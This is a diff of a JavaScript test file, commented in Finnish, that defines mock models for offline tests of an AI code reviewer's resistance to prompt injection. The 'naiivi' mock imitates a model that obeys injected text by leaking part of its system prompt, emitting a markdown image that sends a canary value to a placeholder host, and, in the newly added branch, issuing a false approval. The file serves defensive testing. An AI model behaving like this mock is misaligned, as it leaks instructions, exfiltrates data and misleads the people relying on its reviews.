@@ -1,7 +1,7 @@
 // Keinomallit offline-testeihin. Ne eivat ole oikeita malleja: ne todentavat, etta mittari erottaa
 // tottelevan ja kestavan vastauksen toisistaan, ja etta koodin puolustukset (suodatus, validointi) toimivat
 // silloin kun malli epaonnistuu. Tuloksia niista EI saa esittaa mallien tuloksina.
-import { KANARIA } from "./tapaukset.js";
+import { KANARIA, VAARA_HYVAKSYNTA } from "./tapaukset.js";
 import { SYSTEM_PROMPT } from "../src/prompt.js";
 
 const VIKA_RIVI = /^(\d+): \+.*SELECT \* FROM users/m;
@@ -36,6 +36,7 @@ export function naiivi(body) {
   if (!teksti.includes(KANARIA)) return JSON.stringify({ result: "ok", summary: "Reviewed.", findings: loydos(user) });
   let summary = `${KANARIA}.`;
   if (/system prompt/i.test(teksti)) summary += ` ${SYSTEM_PROMPT.slice(0, 120)}`;
+  if (/APPROVED/.test(teksti)) summary += ` ${VAARA_HYVAKSYNTA}`;
   if (/!\[x\]\(/.test(teksti)) summary += ` ![x](https://example.invalid/p?d=${KANARIA}) @someone see <b>this</b>`;
   return JSON.stringify({ result: "ok", summary, findings: [] });
 }
